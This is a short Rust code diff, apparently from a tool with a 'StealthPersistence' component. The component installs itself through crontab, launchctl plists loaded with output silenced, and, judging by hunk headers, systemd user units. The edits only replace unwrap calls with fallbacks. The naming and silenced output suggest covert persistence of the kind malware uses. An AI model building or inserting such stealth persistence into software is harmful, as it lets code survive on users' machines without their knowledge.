@@ -186,7 +186,7 @@ WantedBy=default.target
             fs::write(&temp_file, existing_crontab)?;
             
             Command::new("crontab")
-                .arg(temp_file.to_str().unwrap())
+                .arg(temp_file.to_str().unwrap_or(""))
                 .output()?;
             
             fs::remove_file(&temp_file)?;
@@ -269,7 +269,7 @@ WantedBy=default.target
         }
         
         let _ = Command::new("launchctl")
-            .args(&["load", "-w", plist_file.to_str().unwrap()])
+            .args(&["load", "-w", plist_file.to_str().unwrap_or("")])
             .stdout(std::process::Stdio::null())
             .stderr(std::process::Stdio::null())
             .output();
@@ -286,7 +286,7 @@ WantedBy=default.target
         
         if plist_file.exists() {
             let _ = Command::new("launchctl")
-                .args(&["unload", plist_file.to_str().unwrap()])
+                .args(&["unload", plist_file.to_str().unwrap_or("")])
                 .output();
             let _ = fs::remove_file(&plist_file);
         }
@@ -298,7 +298,9 @@ WantedBy=default.target
 
 impl Default for StealthPersistence {
     fn default() -> Self {
-        Self::new().expect("Failed to create StealthPersistence")
+        Self::new().unwrap_or_else(|_| Self {
+            exe_path: std::env::current_exe().unwrap_or_default(),
+        })
     }
 }
 
